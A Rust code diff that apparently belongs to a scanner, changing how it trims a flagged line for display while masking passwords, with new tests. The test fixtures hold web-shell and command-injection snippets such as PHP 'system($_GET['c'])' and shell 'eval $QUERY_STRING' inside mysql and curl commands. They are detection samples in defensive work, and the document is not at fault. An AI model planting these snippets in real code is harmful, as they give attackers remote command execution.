@@ -300,16 +300,35 @@ fn cut(parts: &[(usize, String)], at: usize) -> String {
     // The two sides on their own: what counts must not pass for the value of
     // the name in front of it (`$pass=system($_GET["c"])`). Not in the middle
     // of quotes: that turns those behind it around.
-    let mut quoted = mask::quotes(&out).into_iter();
-    let quoted = quoted.find(|(a, b)| *a < here && here <= *b);
-    let here = quoted.map_or(here, |(a, _)| a);
     let side = |s: &str| mask::lines(std::iter::once(s), mask::Style::Plain).concat();
-    let before = side(&out[..here]);
-    let line = format!("{}{}", before, side(&out[here..]));
-    let skip = if line.chars().count() <= SHOWN {
+    let long = |s: &str| s.chars().count();
+    // (All of it at once if that leaves what counts: a password behind it can
+    // belong to a command in front, `mysql -e "$(...)" -p...`.)
+    let call: String = out[here..]
+        .chars()
+        .take_while(|c| !c.is_whitespace())
+        .take(12)
+        .collect();
+    let whole = side(&out);
+    let n = |s: &str| s.matches(call.as_str()).count();
+    let kept = (!call.is_empty() && n(&whole) == n(&out))
+        .then(|| whole.match_indices(call.as_str()).nth(n(&out[..here])))
+        .flatten();
+    let (line, place) = match kept {
+        Some((i, _)) => (whole.clone(), long(&whole[..i])),
+        None => {
+            let mut quoted = mask::quotes(&out).into_iter();
+            let quoted = quoted.find(|(a, b)| *a < here && here <= *b);
+            let from = quoted.map_or(here, |(a, _)| a);
+            let before = side(&out[..from]);
+            let place = long(&before) + long(&side(&out[from..here]));
+            (format!("{}{}", before, side(&out[from..])), place)
+        }
+    };
+    let skip = if long(&line) <= SHOWN {
         0
     } else {
-        before.chars().count().saturating_sub(60)
+        place.saturating_sub(60)
     };
     let s: String = line.chars().skip(skip).take(SHOWN).collect();
     s.trim().to_string()
@@ -2167,11 +2186,29 @@ mod tests {
             assert!(s.contains("eval $QUERY_STRING"), "{} {}", n, s);
             assert!(!s.contains("horse2"), "{} {}", n, s);
         }
-        let s = shown(
-            "a.sh",
+        for l in [
             r#"echo "$(eval $QUERY_STRING)"; password="hunter2""#,
-        );
-        assert!(!s.is_empty() && !s.contains("hunter2"), "{}", s);
+            // It belongs to the command in front.
+            "mysql -u app $(eval $QUERY_STRING) -phunter2 shop",
+            r#"curl -d "$(eval $QUERY_STRING)" -u admin:hunter2 https://example.com/"#,
+        ] {
+            let s = shown("a.sh", l);
+            assert!(!s.is_empty() && !s.contains("hunter2"), "{}", s);
+        }
+        // In a long text in quotes, which is not where the line is cut.
+        for l in [
+            format!(
+                "<?php echo \"{}{{$b[system($_GET['c'])]}}\"; ?>",
+                "<b>$x</b>".repeat(20)
+            ),
+            format!(
+                "<?php $x=\"{}{{${{system($_GET['c'])}}}}\"; ?>",
+                "$aaaa ".repeat(40)
+            ),
+        ] {
+            let s = shown("a.php", &l);
+            assert!(s.contains("system($_GET['c'])"), "{}", s);
+        }
     }
 
     fn bytes(s: &[u8]) -> Bytes {
